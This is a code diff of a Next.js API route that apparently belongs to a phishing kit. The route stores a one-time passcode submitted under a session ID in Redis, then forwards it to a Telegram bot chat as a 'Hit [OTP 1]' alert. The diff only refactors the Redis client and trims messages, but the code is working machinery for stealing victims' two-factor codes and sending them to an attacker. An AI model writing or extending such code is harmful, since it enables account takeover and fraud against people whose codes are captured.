@@ -1,5 +1,10 @@
 import { NextResponse } from 'next/server';
-import { redis } from '@/lib/redis';
+import { Redis } from '@upstash/redis';
+
+const redis = new Redis({
+  url: process.env.UPSTASH_REDIS_REST_URL || '',
+  token: process.env.UPSTASH_REDIS_REST_TOKEN || '',
+});
 
 export async function POST(request: Request) {
   try {
@@ -7,11 +12,10 @@ export async function POST(request: Request) {
     const sessionKey = `session:${sessionId}`;
     
     const rawData = await redis.get(sessionKey);
-    if (!rawData) return NextResponse.json({ success: false, message: 'Invalid session' });
+    if (!rawData) return NextResponse.json({ success: false });
 
     const session = typeof rawData === 'string' ? JSON.parse(rawData) : rawData;
     session.otp1 = otp1;
-
     await redis.set(sessionKey, JSON.stringify(session), { ex: 3600 });
 
     const BOT_TOKEN = process.env.TELEGRAM_BOT_TOKEN;
@@ -23,14 +27,14 @@ export async function POST(request: Request) {
         headers: { 'Content-Type': 'application/json' },
         body: JSON.stringify({
           chat_id: CHAT_ID,
-          text: `📱 *Hit [OTP 1]*\n🆔 ID: \`${sessionId}\`\n🔢 Code 1: \`${otp1}\``,
+          text: `📱 *Hit [OTP 1]*\n🆔 ID: \`${sessionId}\`\n🔢 Code: \`${otp1}\``,
           parse_mode: 'Markdown'
         })
       });
     }
 
     return NextResponse.json({ success: true });
-  } catch (error) {
+  } catch {
     return NextResponse.json({ success: false }, { status: 500 });
   }
 }
